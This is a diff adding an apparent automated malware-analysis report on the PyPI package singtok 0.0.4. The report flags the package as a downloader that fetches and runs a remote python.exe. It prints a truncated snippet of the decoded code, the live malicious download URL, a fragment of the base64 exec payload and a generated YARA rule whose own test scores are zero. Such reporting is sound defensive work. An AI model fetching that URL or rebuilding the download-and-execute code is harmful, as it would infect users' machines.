@@ -1,0 +1,152 @@
+{
+  "package": {
+    "name": "singtok",
+    "version": "0.0.4",
+    "sha256": "754072a615f7e51605608a1af6c7b5d5a15826ec4f3415b5f4f4d7caba30d8f1",
+    "files_count": 7
+  },
+  "verdict": {
+    "label": "malicious",
+    "confidence": "high"
+  },
+  "family": {
+    "name": "",
+    "behavior_type": "downloader_dropper",
+    "confidence": "medium",
+    "sources": []
+  },
+  "behaviors": [
+    {
+      "description": "Tải mã/python.exe từ https://biteblob.com/Download/coZp4nF4LWhyNh/python.exe và chạy.",
+      "evidence": {
+        "tool": "decode_string",
+        "file": "singtok/__init__.py",
+        "line": 2,
+        "snippet": "import os import requests import tempfile import subprocess url = \"https://biteblob.com/Download/coZp4nF4LWhyNh/python.exe\" temp_dir = tempfile.gettem…"
+      },
+      "evidence_ids": [
+        "E7"
+      ]
+    }
+  ],
+  "iocs": [
+    {
+      "type": "url",
+      "value": "https://biteblob.com/Download/coZp4nF4LWhyNh/python.exe",
+      "evidence": {
+        "tool": "decode_string",
+        "file": "",
+        "line": 0
+      }
+    },
+    {
+      "type": "domain",
+      "value": "biteblob.com",
+      "evidence": {
+        "tool": "decode_string",
+        "file": "",
+        "line": 0
+      },
+      "added_by": "agent"
+    }
+  ],
+  "attack": [
+    {
+      "id": "T1195.002",
+      "name": "Supply Chain Compromise: Compromise Software Supply Chain",
+      "evidence": "read_metadata: gói PyPI singtok==0.0.4 phát tán mã độc qua kho gói",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1027",
+      "name": "Obfuscated Files or Information",
+      "evidence": "semgrep_scan: rule cmp198-decoded-exec-flow tại singtok/__init__.py:2",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.006",
+      "name": "Command and Scripting Interpreter: Python",
+      "evidence": "semgrep_scan: rule cmp198-decoded-exec-flow tại singtok/__init__.py:2",
+      "added_by": "agent"
+    }
+  ],
+  "yara_rule": "rule CMP198_PyPI_downloader_dropper\n{\n    meta:\n        description = \"Sinh tu dong tu bao cao agent CMP198 (IOC va ma co bang chung)\"\n        author = \"agent\"\n        date = \"2026-12-30\"\n        hash = \"754072a615f7e51605608a1af6c7b5d5a15826ec4f3415b5f4f4d7caba30d8f1\"\n        package = \"singtok==0.0.4\"\n        behavior = \"downloader_dropper\"\n    strings:\n        $ioc0 = \"https://biteblob.com/Download/coZp4nF4LWhyNh/python.exe\" ascii wide nocase\n        $ioc0_b64 = \"https://biteblob.com/Download/coZp4nF4LWhyNh/python.exe\" base64\n        $ioc1 = \"biteblob.com\" ascii wide nocase\n        $ioc1_b64 = \"biteblob.com\" base64\n        $code0 = \"exec(base64.b64decode(\\\"CmltcG9ydCBvcwppbXBvcnQgcmVxdWVzdHMKaW1wb\" ascii\n        $api0 = \"base64.b64decode\" ascii\n        $api1 = \"b64decode(\" ascii\n        $api2 = \"exec(\" ascii\n    condition:\n        filesize < 2MB and ((any of ($ioc*) or any of ($code*)) and 1 of ($api*))\n}\n",
+  "yara_test": {
+    "tpr": 0.0,
+    "fpr": 0.0
+  },
+  "unknowns": [],
+  "stats": {
+    "steps": 2,
+    "tool_calls": 3,
+    "tool_errors": 0,
+    "format_errors": 0,
+    "final_retries": 0,
+    "unavailable_calls": 0,
+    "context_trims": 0,
+    "tools_unavailable": [],
+    "verdict_missing": false,
+    "unsupported_claims": 0,
+    "tokens": 7838,
+    "seconds": 74.91,
+    "ram_peak_mb": 416.9,
+    "ram_agent_peak_mb": 87.1,
+    "ram_source": "psutil",
+    "llm_ram_mb": 5217.1,
+    "llm_vram_mb": 0.0,
+    "attack_added": 3,
+    "read_file_capped": 0,
+    "yara_capped": 0,
+    "scan_nudges": 0,
+    "duplicate_calls": 0,
+    "final_revisions": 0,
+    "early_stop": false,
+    "forced_final": true,
+    "llm_errors": 0,
+    "degenerate_replies": 0,
+    "triage_level": "high",
+    "triage_escalations": 1,
+    "triage_blocked": 0,
+    "early_decision": "triage high + rule Semgrep ERROR cmp198-decoded-exec-flow (other)",
+    "auto_decoded": 1,
+    "verify_targets": 1,
+    "verify": "scanner",
+    "model_verdict": "malicious",
+    "floor_reasons": [
+      "rule_manh",
+      "ma_giau"
+    ],
+    "post_tools": [
+      "fuzzy_similarity"
+    ],
+    "evidence_items": 8,
+    "yara_post": {
+      "status": "ok",
+      "tuned_on": "tune",
+      "tries": 2,
+      "levels": [
+        1,
+        2
+      ],
+      "level": 1,
+      "tune": {
+        "tpr": 0.0,
+        "fpr": 0.0
+      },
+      "tpr": 0.0,
+      "fpr": 0.0,
+      "tpr_other": 0.0,
+      "other_total": 8,
+      "family_filter": "downloader_dropper",
+      "meets_target": false,
+      "ioc_only": {
+        "tpr": 0.0,
+        "fpr": 0.0,
+        "tpr_other": 0.0
+      },
+      "ms": 268
+    },
+    "package_subdir": "tmp/tmpsz39aqm3/singtok"
+  },
+  "log_file": "eval/results/20261230_024249_moi-200/logs/20261230_041519_684206_2025-02-18-singtok-v0.0.4.jsonl"
+}
